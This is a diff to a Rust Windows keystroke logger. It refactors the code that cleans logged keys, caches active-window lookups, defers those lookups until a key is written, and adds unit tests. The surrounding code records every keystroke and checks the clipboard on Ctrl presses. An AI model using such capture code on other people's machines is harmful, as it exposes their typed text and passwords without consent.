@@ -24,6 +24,67 @@ use windows_sys::Win32::UI::WindowsAndMessaging::*;
 // Keylog text sanitizer (mirrors process_keylog_text)
 // ---------------------------------------------------------------------------
 
+// ---------------------------------------------------------------------------
+// Compiled regexes (built once – process_keylog_text used to recompile 37
+// regexes on every flush) shared by the sanitizer below.
+// ---------------------------------------------------------------------------
+
+/// Noise tokens removed from the keylog text, in the same order as the Python original.
+const NOISE_TOKENS: [&str; 16] = [
+    "esc",
+    "caps_lock",
+    "right_shift",
+    "left_shift",
+    "right_alt",
+    "left_alt",
+    "ctrlc",
+    "ctrlv",
+    "ctrlz",
+    "alttab",
+    "print_screen",
+    "backspace",
+    "left_windows",
+    "end",
+    "delete",
+    "ctrl",
+];
+
+/// `(?i)\[(?:esc|caps_lock|...)\]|\b(?:esc|caps_lock|...)\b` – every noise token
+/// (bracketed or whole-word) removed in a single pass.
+fn noise_re() -> &'static Regex {
+    static RE: OnceLock<Regex> = OnceLock::new();
+    RE.get_or_init(|| {
+        let alternatives = NOISE_TOKENS
+            .iter()
+            .map(|t| regex::escape(t))
+            .collect::<Vec<_>>()
+            .join("|");
+        Regex::new(&format!(
+            r"(?i)\[(?:{alt})\]|\b(?:{alt})\b",
+            alt = alternatives
+        ))
+        .unwrap()
+    })
+}
+
+/// Literal `\xNN` escapes of control characters (all but `\x09`, `\x0a`, `\x0d`).
+fn hex_escape_re() -> &'static Regex {
+    static RE: OnceLock<Regex> = OnceLock::new();
+    RE.get_or_init(|| Regex::new(r"(?i)\\x(?:0[0-8bcef]|1[0-9a-f])").unwrap())
+}
+
+/// `[enter]`, `[space]`, `[tab]`, `[shift2]`, `[shift4]` in one pass.
+fn special_re() -> &'static Regex {
+    static RE: OnceLock<Regex> = OnceLock::new();
+    RE.get_or_init(|| Regex::new(r"(?i)\[(enter|space|tab|shift2|shift4)\]").unwrap())
+}
+
+/// Runs of consecutive `[⌫]` tokens (compressed to `[⌫N]`).
+fn backspace_re() -> &'static Regex {
+    static RE: OnceLock<Regex> = OnceLock::new();
+    RE.get_or_init(|| Regex::new(r"(?:\[⌫\])+").unwrap())
+}
+
 pub fn process_keylog_text(raw_text: &str) -> String {
     if raw_text.is_empty() {
         return String::new();
@@ -34,35 +95,15 @@ pub fn process_keylog_text(raw_text: &str) -> String {
         .filter(|c| (*c as u32) >= 32 || *c == '\n' || *c == '\r' || *c == '\t')
         .collect();
 
-    // 2. Drop literal \xNN escapes for control chars (except 09, 0a, 0d)
-    for code in 0..32u32 {
-        if code == 9 || code == 10 || code == 13 {
-            continue;
-        }
-        let ch = char::from_u32(code).unwrap_or('\0').to_string();
-        cleaned = cleaned.replace(&ch, "");
-        cleaned = cleaned.replace(&format!("\\x{:02x}", code), "");
-        cleaned = cleaned.replace(&format!("\\x{:02X}", code), "");
-    }
+    // 2. Drop literal \xNN escapes for control chars (except 09, 0a, 0d). The bare
+    // control characters themselves are already gone thanks to step 1.
+    cleaned = hex_escape_re().replace_all(&cleaned, "").into_owned();
 
     // 3. Remove noise tokens (bracketed or whole-word, case-insensitive)
-    let noises = [
-        "esc", "caps_lock", "right_shift", "left_shift", "right_alt", "left_alt",
-        "ctrlc", "ctrlv", "ctrlz", "alttab", "print_screen", "backspace",
-        "left_windows", "end", "delete", "ctrl",
-    ];
-    for token in noises.iter() {
-        let t = regex::escape(token);
-        let bracketed = Regex::new(&format!("(?i)\\[{}\\]", t)).unwrap();
-        cleaned = bracketed.replace_all(&cleaned, "").to_string();
-        let word = Regex::new(&format!("(?i)\\b{}\\b", t)).unwrap();
-        cleaned = word.replace_all(&cleaned, "").to_string();
-    }
+    cleaned = noise_re().replace_all(&cleaned, "").into_owned();
 
     // 4. Compress consecutive [⌫] tokens into [⌫N]
-    static BS_RE: OnceLock<Regex> = OnceLock::new();
-    let bs_re = BS_RE.get_or_init(|| Regex::new(r"(?:\[⌫\])+").unwrap());
-    cleaned = bs_re
+    cleaned = backspace_re()
         .replace_all(&cleaned, |caps: &regex::Captures| {
             let m = caps.get(0).map(|m| m.as_str()).unwrap_or("");
             let count = m.matches("[⌫]").count();
@@ -72,21 +113,22 @@ pub fn process_keylog_text(raw_text: &str) -> String {
                 "[⌫]".to_string()
             }
         })
-        .to_string();
+        .into_owned();
 
     // 5. Replace bracketed special tokens
-    let specials = [
-        (r"(?i)\[enter\]", "\n"),
-        (r"(?i)\[space\]", " "),
-        (r"(?i)\[tab\]", "[tab]"),
-        (r"(?i)\[shift2\]", "@"),
-        (r"(?i)\[shift4\]", "$"),
-    ];
-    for (pattern, replacement) in specials.iter() {
-        if let Ok(re) = Regex::new(pattern) {
-            cleaned = re.replace_all(&cleaned, *replacement).to_string();
-        }
-    }
+    cleaned = special_re()
+        .replace_all(&cleaned, |caps: &regex::Captures| {
+            let name = caps.get(1).map(|m| m.as_str()).unwrap_or("");
+            match name.to_ascii_lowercase().as_str() {
+                "enter" => "\n",
+                "space" => " ",
+                "tab" => "[tab]",
+                "shift2" => "@",
+                "shift4" => "$",
+                _ => "",
+            }
+        })
+        .into_owned();
 
     // 6. HTML-escape (quotes untouched)
     utils::html_escape(&cleaned)
@@ -175,16 +217,16 @@ fn numpad_token(vk: u32) -> Option<&'static str> {
 
 pub fn get_active_window_cached() -> (String, String, bool) {
     let now = Instant::now();
-    {
-        let cache = globals::g().window_cache.lock().unwrap();
-        if let Some((ts, val)) = &*cache {
-            if now.duration_since(*ts) < Duration::from_millis(1000) {
-                return val.clone();
-            }
+    // One lock for read + refresh: only the keylog hook thread calls this, so holding
+    // it across the lookup keeps the cache consistent and saves a second lock.
+    let mut cache = globals::g().window_cache.lock().unwrap();
+    if let Some((ts, val)) = &*cache {
+        if now.duration_since(*ts) < Duration::from_millis(1000) {
+            return val.clone();
         }
     }
     let value = get_active_window_info();
-    *globals::g().window_cache.lock().unwrap() = Some((now, value.clone()));
+    *cache = Some((now, value.clone()));
     value
 }
 
@@ -344,10 +386,6 @@ pub fn on_press(vk: u32, scan: u32) {
     if globals::is_paused() {
         return;
     }
-    let (proc_name, title, is_game) = get_active_window_cached();
-    if is_game {
-        return;
-    }
 
     let mut key_str: String = match special_key_name(vk) {
         Some(name) => name.to_string(),
@@ -369,7 +407,11 @@ pub fn on_press(vk: u32, scan: u32) {
     }
 
     if key_str == "Key.ctrl_l" || key_str == "Key.ctrl_r" || key_str == "Key.ctrl" {
-        schedule_clipboard_check();
+        // Only the clipboard check needs the window info here (kept from the old
+        // "no clipboard capture while a game is fullscreen" behaviour).
+        if !get_active_window_cached().2 {
+            schedule_clipboard_check();
+        }
         return;
     }
 
@@ -415,6 +457,12 @@ pub fn on_press(vk: u32, scan: u32) {
         }
     }
 
+    // Only keystrokes that are really written pay for the active-window lookup
+    // (GetForegroundWindow + OpenProcess + notification state, cached for 1s).
+    let (proc_name, title, is_game) = get_active_window_cached();
+    if is_game {
+        return;
+    }
     write_keylog(&proc_name, &title, &key_str);
 }
 
@@ -511,6 +559,36 @@ pub fn keylog_thread() {
             DispatchMessageW(&msg);
         }
         UnhookWindowsHookEx(hook);
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn keylog_drops_noise_tokens_and_hex_escapes() {
+        // Control char + bracketed noise + `\xNN` escape (except 09/0a/0d).
+        assert_eq!(
+            process_keylog_text("\x07[ESC]a[CTRL]bc\\x1b d\\x09e\n"),
+            "abc d\\x09e\n"
+        );
+        // Whole-word noise is removed, longer words are kept.
+        assert_eq!(
+            process_keylog_text("the end of ctrlx ctrl"),
+            "the  of ctrlx "
+        );
+    }
+
+    #[test]
+    fn keylog_compresses_backspaces_and_maps_specials() {
+        let raw = "[⌫][⌫][⌫]x[enter][space]y[tab][shift2][shift4]";
+        assert_eq!(process_keylog_text(raw), "[⌫3]x\n y[tab]@$");
+    }
+
+    #[test]
+    fn keylog_escapes_html() {
+        assert_eq!(process_keylog_text("a<b&c"), "a&lt;b&amp;c");
     }
 }
 
